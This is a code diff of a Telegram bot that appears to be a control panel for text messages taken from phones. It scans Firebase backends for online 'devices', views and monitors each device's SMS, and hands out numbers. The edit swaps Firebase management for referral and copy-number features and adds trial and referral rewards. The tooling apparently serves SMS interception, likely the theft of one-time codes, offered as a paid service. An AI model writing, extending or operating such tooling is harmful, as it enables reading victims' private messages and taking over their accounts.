-        await _safe_edit_callback_message(
-            q,
-            "❌ Invalid Firebase.",
-            parse_mode="HTML",
-            reply_markup=manage_fb_kb(uid),
-        )
-        return
-    url, tag = fb_list[idx]
-    await _safe_edit_callback_message(
-        q, f"⏳ Scanning <code>{_esc(tag)}</code>...", parse_mode="HTML"
-    )
-    devices = await fetch_devices_from_one(url, tag, only_online=True)
-    online, offline = await fetch_counts_from_one(url, tag)
-    sess["devices"] = devices or {}
-    sess["online_count"] = len(devices or {})
-    sess["offline_count"] = offline
-    sess["total_count"] = sess["online_count"] + offline
-    sess["device_page"] = 0
-    sess["fb_list"] = fb_list
-    await _show_cached_device_list(q, sess)
-
-
-async def delete_fb_callback(
-    update: Update, context: ContextTypes.DEFAULT_TYPE
-):
-    q = update.callback_query
-    await q.answer()
-    if not await _require_access(update, context, edit_target=q.message):
-        return
-    uid = q.from_user.id
-    sess = await _ensure_session(uid)
-    try:
-        idx = int(q.data.split(":", 1)[1])
-        fb_list = sess.get("fb_list", [])
-        if 0 <= idx < len(fb_list):
-            fb_list.pop(idx)
-    except Exception:
-        pass
-    await _safe_edit_callback_message(
-        q,
-        "🗑 Firebase removed.",
-        parse_mode="HTML",
-        reply_markup=manage_fb_kb(uid),
+        reply_markup=connect_inline_kb(uid),
     )
 
 
@@ -3667,66 +3444,55 @@ async def callback_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await admin_callback(update, context)
         return
 
-    if data == "generate_number":
-        await generate_number_callback(update, context)
+    if data in ("generate_number", "get_number", "scan_active"):
+        await get_number_callback(update, context)
         return
-    if data == "scan_active":
-        await scan_active_callback(update, context)
-        return
+
     if data == "device_list":
         await device_list_callback(update, context)
         return
-    if data == "menu_back":
-        await menu_back_callback(update, context)
-        return
+
     if data.startswith("devpage:"):
         await device_page_callback(update, context)
         return
+
     if data.startswith("dev:"):
         await device_view_callback(update, context)
         return
+
     if data.startswith("sms:"):
         await sms_view_callback(update, context)
         return
+
     if data.startswith("sms_refresh:"):
         await sms_refresh_callback(update, context)
         return
+
     if data.startswith("smsmon_stop:"):
         await sms_monitor_stop_callback(update, context)
         return
-    if data == "manage_firebase":
-        await manage_firebase_callback(update, context)
-        return
-    if data.startswith("scan_fb:"):
-        await scan_fb_callback(update, context)
-        return
-    if data.startswith("delete_fb:"):
-        await delete_fb_callback(update, context)
-        return
-    if data == "add_fb":
-        await add_fb_callback(update, context)
-        return
-    if data.startswith("fbnoop:"):
-        await q.answer()
+
+    if data.startswith("copy_num:"):
+        await copy_num_callback(update, context)
         return
 
-    await q.answer()
+    if data == "refer_earn":
+        await refer_earn_callback(update, context)
+        return
+
+    if data == "copy_ref":
+        await copy_ref_callback(update, context)
+        return
+
+    if data == "menu_back":
+        await menu_back_callback(update, context)
+        return
 
 
 # ============================================================
 # MAIN
 # ============================================================
 def main():
-    global bot_instance
-    print("=" * 60)
-    print(f"  {BRAND_NAME}")
-    print(f"  Admins: {ADMIN_IDS}")
-    print(f"  Max Firebases: {MAX_FIREBASES}")
-    print(
-        f"  Trial: {NEW_USER_TRIAL_MINUTES} min | Referral: {format_duration_seconds(REFERRAL_SECONDS)}"
-    )
-    print("=" * 60)
-
     app = (
         Application.builder()
         .token(BOT_TOKEN)
@@ -3734,7 +3500,6 @@ def main():
         .post_stop(_post_stop)
         .build()
     )
-    bot_instance = app.bot
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("admin", admin_cmd))
@@ -3742,14 +3507,10 @@ def main():
     app.add_handler(
         MessageHandler(filters.TEXT & ~filters.COMMAND, text_router)
     )
-
     app.add_error_handler(_error_handler)
 
-    app.run_polling(
-        allowed_updates=Update.ALL_TYPES,
-        drop_pending_updates=False,
-        close_loop=False,
-    )
+    logger.info("Starting %s polling...", BRAND_NAME)
+    app.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
 
 
 if __name__ == "__main__":
